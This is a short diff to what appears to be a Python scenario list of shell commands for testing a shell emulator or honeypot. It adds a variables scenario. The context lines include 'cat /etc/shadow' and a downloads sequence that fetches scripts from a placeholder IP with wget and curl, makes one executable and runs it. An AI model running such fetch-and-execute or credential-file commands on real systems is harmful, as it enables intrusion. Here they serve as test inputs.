@@ -72,6 +72,11 @@ SCENARIOS = {
         "who", "last -n 3", "grep -c root /etc/passwd", "tail -n 2 /etc/passwd",
         "cat /etc/shadow", "su nosuch", "sudo -l", "hostnamectl",
     ],
+    "variables": [
+        "X=42", "echo $X", "printenv X", "printenv X && echo set || echo unset",
+        "Q='two words'", "echo $Q", "export X=7", "echo $X", "printenv X",
+        "V=$(uname -r)", "echo $V", "P=$(echo bHMgLWxh | base64 -d)", "echo $P",
+    ],
     "downloads": [
         "wget http://203.0.113.50/x.sh", "curl -O http://203.0.113.50/y.sh",
         "ls -l", "chmod +x x.sh", "./x.sh",
